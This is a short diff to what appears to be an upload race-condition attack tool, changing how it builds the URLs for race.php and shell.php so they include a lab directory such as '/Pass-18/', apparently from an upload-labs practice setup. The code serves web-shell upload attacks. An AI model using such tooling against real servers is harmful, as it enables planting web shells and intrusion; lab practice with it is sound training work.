@@ -190,9 +190,9 @@ def _run_race_mode(args, headers_clean, body, host, scheme, path, method, payloa
 
     # Determine upload path from request path
     upload_dir = path.rsplit('/', 1)[0] if '/' in path else ''
-    # Construct race.php URL
-    race_php_url = '{}/upload/race.php'.format(base_url)
-    shell_php_url = '{}/upload/shell.php'.format(base_url)
+    # Construct race.php URL (include the pass directory, e.g. /Pass-18/)
+    race_php_url = '{}{}/upload/race.php'.format(base_url, upload_dir)
+    shell_php_url = '{}{}/upload/shell.php'.format(base_url, upload_dir)
 
     # Shared state
     success_lock = threading.Lock()
